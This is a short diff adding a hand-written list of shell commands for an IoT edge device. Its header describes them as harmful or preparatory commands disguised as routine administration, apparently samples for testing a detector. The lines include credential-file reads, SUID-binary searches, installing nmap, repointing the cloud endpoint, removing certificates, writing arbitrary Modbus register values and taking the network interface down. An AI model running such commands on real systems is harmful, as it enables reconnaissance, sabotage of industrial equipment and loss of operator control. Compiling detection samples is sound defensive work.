@@ -1,0 +1,20 @@
+# Written by hand: harmful or preparatory commands which look like ordinary administration.
+# A model of the text alone is expected to miss most of these.
+sudo tedge config set c8y.url tenant.example.org
+sudo tedge config set shell.timeout 24h
+sudo tedge disconnect c8y
+sudo tedge cert remove
+cat /etc/passwd
+cat /etc/mosquitto/mosquitto.conf
+ps aux
+netstat -tulpn
+sudo tedge mqtt pub te/device/main///cmd/restart/x1 '{"status":"init"}'
+sudo dpkg -i /opt/update/agent.deb
+wget https://downloads.example.com/agent_1.2.deb
+sudo apt-get install -y nmap
+sudo systemctl stop modbus-gateway
+echo 1 > /sys/class/gpio/gpio17/value
+modbus write --ip 192.168.1.10 --register 40001 --value 9999
+sudo ip link set eth0 down
+find / -perm -4000 -type f
+python3 /home/admin/job.py
